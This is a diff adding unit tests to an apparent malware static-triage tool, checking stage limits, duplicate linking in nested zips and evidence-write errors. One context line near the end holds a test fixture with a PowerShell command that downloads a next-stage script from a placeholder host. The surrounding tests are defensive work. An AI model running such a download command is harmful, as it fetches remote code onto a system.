@@ -461,6 +461,63 @@ class TestStageTools(unittest.IsolatedAsyncioTestCase):
         self.assertEqual(len(shallow_data["stages"]), 1)
         self.assertTrue(any("max_depth=0" in gap for gap in shallow_data["gaps"]))
 
+    async def _run_static_fixture(self, sample: Path) -> dict:
+        with patch.object(stages, "_run_stage_tool", return_value={"status": "ok", "output": "fixture"}):
+            preview = await stages.multistage_static_triage(str(sample))
+        json_path = next(
+            Path(line.removeprefix("Saved: ")) for line in preview.splitlines()
+            if line.startswith("Saved: ") and line.endswith("report.json")
+        )
+        report = json.loads(json_path.read_text(encoding="utf-8"))
+        markdown = json_path.with_suffix(".md").read_text(encoding="utf-8")
+        self.assertEqual(result_status(preview), report["status"])
+        self.assertIn(f"**Report status**: `{report['status']}`", markdown)
+        for gap in report["gaps"]:
+            self.assertIn(gap, markdown)
+        return report
+
+    async def test_stage_limit_reports_pending_candidates(self):
+        sample = self._write_sample("letters.zip", _zip_bytes({
+            "a.txt": b"First document", "b.txt": b"Second document", "c.txt": b"Third document",
+        }))
+        with patch.object(stages, "MAX_STAGE_ANALYSIS_STAGES", 2):
+            report = await self._run_static_fixture(sample)
+        self.assertEqual(len(report["stages"]), 2)
+        self.assertEqual(report["status"], "partial")
+        self.assertEqual(len(report["gaps"]), 1)
+        self.assertIn("Stage analysis limit reached (2)", report["gaps"][0])
+        self.assertIn("2 unique candidates", report["gaps"][0])
+
+    async def test_stage_limit_links_duplicate_without_false_gap(self):
+        sample = self._write_sample("folders.zip", _zip_bytes({
+            "first.zip": _zip_bytes({"a.txt": b"Shared document"}),
+            "second.zip": _zip_bytes({"b.txt": b"Shared document"}),
+        }))
+        with patch.object(stages, "MAX_STAGE_ANALYSIS_STAGES", 4):
+            report = await self._run_static_fixture(sample)
+        self.assertEqual(report["status"], "ok")
+        self.assertEqual(report["gaps"], [])
+        self.assertEqual(len(report["stages"]), 4)
+        self.assertCountEqual(report["stages"][-1]["parent_ids"], ["S002", "S003"])
+
+    async def test_stage_evidence_write_error_is_partial(self):
+        sample = self._write_sample("document.txt", b"Test document")
+        original_open = Path.open
+
+        def deny_evidence(path, *args, **kwargs):
+            if path.name == "evidence.txt":
+                raise PermissionError("fixture")
+            return original_open(path, *args, **kwargs)
+
+        with patch.object(Path, "open", deny_evidence):
+            report = await self._run_static_fixture(sample)
+        stage = report["stages"][0]
+        self.assertEqual(report["status"], "partial")
+        self.assertEqual(stage["status"], "partial")
+        self.assertEqual(stage["evidence_path"], "")
+        self.assertIn("Could not save stage evidence: PermissionError", stage["notes"])
+        self.assertTrue(any("S001" in gap and "PermissionError" in gap for gap in report["gaps"]))
+
     async def test_multistage_fetch_disabled_does_not_contact_network(self):
         root = self._write_sample("script.ps1", b"powershell -c IWR https://stage.example.com/next.ps1")
         async def simple(path, *args, **kwargs):
